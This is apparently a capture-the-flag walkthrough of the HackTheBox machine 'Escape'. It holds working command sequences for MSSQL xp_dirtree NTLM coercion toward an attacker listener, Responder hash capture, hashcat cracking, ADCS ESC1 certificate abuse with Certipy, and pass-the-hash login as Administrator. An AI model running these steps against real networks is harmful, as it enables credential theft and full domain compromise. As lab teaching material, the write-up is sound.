@@ -1,0 +1,288 @@
+---
+title: "Escape"
+description: "HackTheBox Escape: a PDF on the Public SMB share gives MSSQL access, xp_dirtree coerces sql_svc NTLMv2 for cracking, an SQL error log reveals Ryan.Cooper, and ADCS ESC1 yields Administrator via Certipy."
+date: "2026-12-30"
+difficulty: "Medium"
+published: true
+---
+
+# Escape
+
+[Machine link](https://app.hackthebox.com/machines/Escape)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Escape |
+| **Platform** | Hack The Box |
+| **Difficulty** | Medium |
+| **OS** | Windows |
+| **Release** | 2023-02-25, retired 2023-06-17 |
+| **Target** | 10.129.9.86 |
+| **Domain** | sequel.htb |
+| **Attack vector** | SMB guest share enumeration, MSSQL `xp_dirtree` NTLM coercion with Responder, NTLMv2 cracking, WinRM, AD CS ESC1 with Certify and Certipy, pass-the-hash |
+
+## Summary
+
+Escape is a Medium difficulty Windows Active Directory machine. Guest access to the SMB `Public` share exposes a PDF containing temporary MSSQL credentials. Using `xp_dirtree`, we coerce the MSSQL service account to authenticate to us and capture its NTLMv2 hash with Responder; the hash is crackable with hashcat. With those credentials we gain WinRM access, where an SQL error log reveals the password for `ryan.cooper`. Enumerating AD CS shows that the `UserAuthentication` certificate template is vulnerable to ESC1: `Domain Users` can enroll and supply an arbitrary subject, so we request a certificate for `administrator@sequel.htb`, obtain the administrator's NTLM hash via Certipy, and finish with a pass-the-hash WinRM session.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -sV 10.129.9.86
+```
+
+```text
+PORT     STATE SERVICE       VERSION
+53/tcp   open  domain        Simple DNS Plus
+88/tcp   open  kerberos-sec  Microsoft Windows Kerberos
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: sequel.htb, Site: Default-First-Site-Name)
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+593/tcp  open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP (Domain: sequel.htb, Site: Default-First-Site-Name)
+1433/tcp open  ms-sql-s      Microsoft SQL Server 2019 15.00.2000
+3268/tcp open  ldap          Microsoft Windows Active Directory LDAP (Domain: sequel.htb, Site: Default-First-Site-Name)
+3269/tcp open  globalcatLDAPssl?
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+Service Info: Host: DC; OS: Windows
+```
+
+```bash
+echo "10.129.9.86 sequel.htb" | sudo tee -a /etc/hosts
+```
+
+### Task 1
+
+**What is the domain name for Escape as enumerated from the LDAP service?**
+
+**Answer:** `sequel.htb`
+
+### Task 2
+
+**What is the name of the non-standard SMB share on Escape?**
+
+```bash
+smbclient -L sequel.htb
+```
+
+```text
+        Sharename       Type      Comment
+        ---------       ----      -------
+        ADMIN$          Disk      Remote Admin
+        C$              Disk      Default share
+        IPC$            IPC       Remote IPC
+        NETLOGON        Disk      Logon server share
+        Public          Disk
+        SYSVOL          Disk      Logon server share
+```
+
+**Answer:** `Public`
+
+### Task 3
+
+**What is the password for the PublicUser on MSSQL?**
+
+The `Public` share holds one PDF:
+
+```console
+smbclient \\\\sequel.htb\\Public
+smb: \> ls
+  SQL Server Procedures.pdf           A    49551  Fri Nov 18 14:39:43 2022
+smb: \> get "SQL Server Procedures.pdf"
+```
+
+Under **Bonus**, the PDF gives the credentials `PublicUser` and `Guest…Write1`.
+
+**Answer:** `Guest…Write1`
+
+### Task 4
+
+**What user is the MSSQL instance running as?**
+
+Log in to MSSQL with the credentials from the PDF and trigger an outbound SMB share access with `xp_dirtree` while Responder listens on `tun0`:
+
+```bash
+mssqlclient.py PublicUser:Guest…Write1@10.129.9.86
+```
+
+```console
+SQL (PublicUser  guest@master)> xp_dirtree \\10.10.15.70\test
+```
+
+```bash
+sudo responder -I tun0
+```
+
+```text
+[SMB] NTLMv2-SSP Client   : 10.129.9.86
+[SMB] NTLMv2-SSP Username : sequel\sql_svc
+[SMB] NTLMv2-SSP Hash     : sql_svc::sequel:2ae4…[truncated]
+```
+
+**Answer:** `sql_svc`
+
+### Task 5
+
+Crack the captured NTLMv2 hash with hashcat in autodetect mode:
+
+```bash
+hashcat sequel.hash /usr/share/wordlists/rockyou.txt
+```
+
+```text
+sql_svc::sequel:2ae4…[truncated]:REGG…onnie
+```
+
+**Answer:** `REGG…onnie`
+
+### Task 6
+
+**What is the Ryan.Cooper user's password?**
+
+Log in with Evil-WinRM as `sql_svc` and read `C:\SQLServer\Logs\ERRORLOG.BAK`, where failed logons leak the plaintext password in the reason text:
+
+```bash
+evil-winrm -i 10.129.9.86 -u sql_svc -p 'REGG…onnie'
+```
+
+```console
+*Evil-WinRM* PS C:\SQLServer\Logs> type ERRORLOG.BAK
+2022-11-18 13:43:07.44 Logon  Logon failed for user 'sequel.htb\Ryan.Cooper'. Reason: Password did not match that for the login provided. [CLIENT: 127.0.0.1]
+2022-11-18 13:43:07.48 Logon  Error: 18456, Severity: 14, State: 8.
+2022-11-18 13:43:07.48 Logon  Logon failed for user 'Nucle…to3'. Reason: Password did not match that for the login provided. [CLIENT: 127.0.0.1]
+```
+
+**Answer:** `Nucle…to3`
+
+### Task 7: User Flag
+
+**Submit the flag located on the Ryan.Cooper user's desktop.**
+
+```bash
+evil-winrm -i 10.129.9.86 -u Ryan.Cooper -p 'Nucle…to3'
+```
+
+```console
+*Evil-WinRM* PS C:\Users\Ryan.Cooper\Desktop> type user.txt
+0af3…ab5b
+```
+
+---
+
+## Privilege Escalation
+
+### Task 8
+
+**What is the name of the vulnerable ADCS template on Escape?**
+
+ADCS stands for Active Directory Certificate Services. Upload `Certify.exe` from `https://github.com/Flangvik/SharpCollection/blob/master/NetFramework_4.7_Any/Certify.exe` and enumerate certificate authorities and templates:
+
+```console
+*Evil-WinRM* PS C:\Users\Ryan.Cooper\Desktop> .\certify.exe enum-cas
+[*] Root CAs
+    Cert SubjectName : CN=sequel-DC-CA, DC=sequel, DC=htb
+
+    Enabled Certificate Templates:
+        UserAuthentication
+        DirectoryEmailReplication
+        DomainControllerAuthentication
+        KerberosAuthentication
+        EFSRecovery
+        EFS
+        DomainController
+        WebServer
+        Machine
+        User
+        SubCA
+        Administrator
+
+*Evil-WinRM* PS C:\Users\Ryan.Cooper\Desktop> .\certify.exe enum-templates
+      Enrollment Rights : sequel\Domain Admins
+                          sequel\Domain Users
+                          sequel\Enterprise Admins
+```
+
+`sequel\Domain Users` has Enrollment Rights for the template. Confirm the ESC1 condition with Certipy, installed from `https://github.com/ly4k/Certipy/wiki/04-%E2%80%90-Installation`:
+
+```bash
+certipy find -u ryan.cooper -p 'Nucle…to3' -target sequel.htb -text -stdout -vulnerable
+```
+
+```text
+    Template Name                       : UserAuthentication
+    Client Authentication               : True
+    Enrollee Supplies Subject           : True
+    Requires Manager Approval           : False
+    Authorized Signatures Required      : 0
+    [+] User Enrollable Principals      : SEQUEL.HTB\Domain Users
+    [!] Vulnerabilities
+      ESC1                              : Enrollee supplies subject and template allows client authentication.
+```
+
+Certipy prints DNS resolution warnings for `sequel.htb` and `dc.sequel.htb`, but still retrieves the template data over LDAP and identifies the vulnerability.
+
+**Answer:** `UserAuthentication`
+
+### Task 9
+
+**What is the administrator user's NTLM hash?**
+
+Request a certificate as `administrator@sequel.htb` using the vulnerable template, then authenticate with the PFX to get the TGT and NT hash:
+
+```bash
+certipy req -u ryan.cooper -p 'Nucle…to3' -target sequel.htb -upn administrator@sequel.htb -ca sequel-dc-ca -template UserAuthentication
+```
+
+```text
+[*] Got certificate with UPN 'administrator@sequel.htb'
+[*] Saving certificate and private key to 'administrator.pfx'
+```
+
+```bash
+certipy auth -pfx administrator.pfx -dc-ip 10.129.9.86 -domain sequel.htb
+```
+
+```text
+[*] Got TGT
+[*] Got hash for 'administrator@sequel.htb': aad3b435b51404eeaad3b435b51404ee:a52f…f4ee
+```
+
+**Answer:** `a52f…f4ee`
+
+### Task 10: Root Flag
+
+Log in with the Administrator NT hash via pass-the-hash:
+
+```bash
+evil-winrm -i sequel.htb -u administrator -H a52f…f4ee
+```
+
+```console
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> type root.txt
+f4db…0f8f
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Escape](/images/writeups/hackthebox/escape-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Readable shares can hold credentials.** The guest `Public` share contained `SQL Server Procedures.pdf` with the `PublicUser` MSSQL login.
+- **`xp_dirtree` turns SQL access into NTLM coercion.** Pointing it at our SMB listener captured the `sql_svc` NTLMv2 hash, which cracked with rockyou.
+- **SQL error logs leak passwords.** `ERRORLOG.BAK` recorded the mistyped `Ryan.Cooper` password in a failed-logon message and gave WinRM access as that user.
+- **ESC1 abuses arbitrary subject enrollment.** `UserAuthentication` allowed `Domain Users` to enroll and supply `administrator@sequel.htb`, so Certipy retrieved the Administrator hash without ever cracking it.
